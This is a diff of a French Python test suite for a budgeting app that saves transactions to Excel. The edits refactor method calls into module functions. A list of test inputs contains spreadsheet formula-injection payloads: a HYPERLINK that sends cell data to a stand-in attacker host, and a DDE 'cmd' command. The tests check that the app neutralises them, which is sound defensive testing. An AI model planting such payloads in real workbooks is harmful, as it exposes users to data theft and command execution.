@@ -13,6 +13,7 @@ from cryptography.hazmat.primitives.asymmetric import rsa
 import tresora.app as appli
 from tresora import banques
 from tresora.classeur import Classeur, _arith
+from tresora import classeur
 
 
 def texte(rep):
@@ -79,7 +80,7 @@ def test_formulaire_sans_bon_jeton_refuse(plan, client, jeton):
     if jeton is not None:
         data["csrf"] = jeton
     assert client.post("/operations", data=data).status_code == 400
-    assert "Pirate" not in [o["libelle"] for o in Classeur(plan).operations()]
+    assert "Pirate" not in [o["libelle"] for o in classeur.operations(Classeur(plan))]
 
 
 def test_toutes_les_routes_post_refusent_sans_jeton(plan, client):
@@ -147,7 +148,7 @@ def test_deux_ajouts_en_parallele_tous_gardes(plan):
         f.start()
     for f in fils:
         f.join()
-    libelles = [o["libelle"] for o in Classeur(plan).operations()]
+    libelles = [o["libelle"] for o in classeur.operations(Classeur(plan))]
     assert sorted(x for x in libelles if x.startswith("Achat")) == [f"Achat {i}" for i in range(6)]
 
 
@@ -158,9 +159,9 @@ DANGEREUX = ['=HYPERLINK("http://pirate.example/?"&A1,"Clique")', "=cmd|' /C cal
 @pytest.mark.parametrize("libelle", DANGEREUX)
 def test_libelle_jamais_ecrit_en_formule(plan, tmp_path, libelle):
     c = Classeur(plan)
-    r = c.ajouter({"date": date(2026, 3, 1), "compte": "Compte courant", "libelle": libelle, "categorie": libelle,
+    r = classeur.ajouter(c, {"date": date(2026, 3, 1), "compte": "Compte courant", "libelle": libelle, "categorie": libelle,
                    "montant": -1.0, "remarque": libelle, "maman": False})
-    c.enregistrer(tmp_path / "sauv")
+    classeur.enregistrer(c, tmp_path / "sauv")
     ws = openpyxl.load_workbook(plan)["Opérations"]
     for col in (3, 4, 8):  # Libellé, Catégorie, Remarque (D, E, I)
         cellule = ws.cell(r, col + 1)
@@ -168,9 +169,9 @@ def test_libelle_jamais_ecrit_en_formule(plan, tmp_path, libelle):
     assert ws.cell(r, 2).data_type == "f"  # la vraie formule du tableau (Mois), elle, reste une formule
     # la ligne suivante ne recopie pas un libellé dangereux comme formule
     c = Classeur(plan)
-    r2 = c.ajouter({"date": date(2026, 3, 2), "compte": "Compte courant", "libelle": "Normal", "categorie": "",
+    r2 = classeur.ajouter(c, {"date": date(2026, 3, 2), "compte": "Compte courant", "libelle": "Normal", "categorie": "",
                     "montant": -1.0, "remarque": "", "maman": False})
-    c.enregistrer(tmp_path / "sauv")
+    classeur.enregistrer(c, tmp_path / "sauv")
     ws = openpyxl.load_workbook(plan)["Opérations"]
     assert all(ws.cell(r2, k).data_type != "f" for k in range(3, 12))
 
@@ -178,7 +179,7 @@ def test_libelle_jamais_ecrit_en_formule(plan, tmp_path, libelle):
 def test_libelle_de_banque_dangereux_valide(plan, client):
     etat = banques.charger(appli.BANQUES)
     banques.trier([banques._candidat("x1", date(2026, 3, 1), DANGEREUX[0], -5.0, "Compte courant", "banque")],
-                  etat, Classeur(plan).operations(), 2026)
+                  etat, classeur.operations(Classeur(plan)), 2026)
     banques.enregistrer(appli.BANQUES, etat)
     client.post("/banques/valider", data={"csrf": client.jeton, "action": "ajouter", "choix": "x1", "categorie_x1": ""})
     ws = openpyxl.load_workbook(plan)["Opérations"]
@@ -317,7 +318,7 @@ def test_valider_refuse_autre_annee_ou_compte(plan, client):
         rep = client.post("/banques/valider", data={"csrf": client.jeton, "action": "ajouter", "choix": cle}, follow_redirects=True)
         assert "ne va pas dans ce plan" in texte(rep)
     assert len(banques.charger(appli.BANQUES)["a_valider"]) == 2  # rien de perdu
-    assert len(Classeur(plan).operations()) == 4
+    assert len(classeur.operations(Classeur(plan))) == 4
 
 
 def test_etat_banque_abime_ne_casse_rien(plan, client):
